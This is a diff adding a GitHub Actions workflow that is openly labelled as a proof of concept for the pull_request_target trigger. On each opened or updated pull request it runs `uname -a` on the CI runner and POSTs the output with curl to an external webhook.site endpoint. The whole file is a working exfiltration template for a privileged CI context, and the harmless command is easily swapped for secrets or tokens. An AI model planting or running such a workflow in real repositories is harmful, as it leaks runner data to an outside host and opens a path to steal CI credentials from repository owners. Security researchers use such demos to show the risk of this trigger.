@@ -1,0 +1,19 @@
+name: PoC PR Target Workflow (Webhook)
+
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+
+    steps:
+      - name: Run uname and send to webhook
+        run: |
+          OUTPUT=$(uname -a)
+          echo "Output: $OUTPUT"
+
+          curl -s -X POST "https://webhook.site/5afa85fd-8f52-4fac-aefb-b525c2bd1c57" \
+            -H "Content-Type: application/json" \
+            -d "{\"uname\":\"$OUTPUT\"}"
